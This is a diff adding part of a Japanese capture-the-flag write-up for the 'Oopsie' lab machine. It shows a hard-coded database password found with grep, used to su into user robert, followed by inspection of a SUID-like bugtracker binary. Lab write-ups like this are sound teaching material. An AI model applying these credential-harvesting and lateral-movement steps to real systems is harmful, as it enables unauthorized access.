@@ -154,10 +154,52 @@ Password: MEGACORP_4dm1n!!
 su: Authentication failure
 ```
 
+robertをgrepすると、パスワードが平文で見つかり、
+これでログインできる。
+```
+www-data@oopsie:/var/www/html/cdn-cgi/login$ cat * | grep robert
+cat * | grep robert
+$conn = mysqli_connect('localhost','robert','M3g4C0rpUs3r!','garage');
 
+www-data@oopsie:/var/www/html/cdn-cgi/login$ su robert
+su robert
+Password: M3g4C0rpUs3r!
 
+robert@oopsie:/var/www/html/cdn-cgi/login$ ls /root              
+ls /root
+ls: cannot open directory '/root': Permission denied
+```
 
+ただ、まだroot権限は得られていない。
+robertのid情報を見てみると、
+bugtrackerグループに属していることがわかる。
+```
+robert@oopsie:/var/www/html/cdn-cgi/login$ id
+id
+uid=1000(robert) gid=1000(robert) groups=1000(robert),1001(bugtracker)
 
+robert@oopsie:/var/www/html/cdn-cgi/login$ which bugtracker
+which bugtracker
+/usr/bin/bugtracker
+```
+
+```/usr/bin```にはパスが通っているので、
+bugtrackerを実行してみる。
+```
+robert@oopsie:/var/www/html/cdn-cgi/login$ bugtracker
+bugtracker
+
+------------------
+: EV Bug Tracker :
+------------------
+
+Provide Bug ID: 11
+11
+---------------
+
+cat: /root/reports/11: No such file or directory
+
+```
 
 
 FTPに繋いでみる。
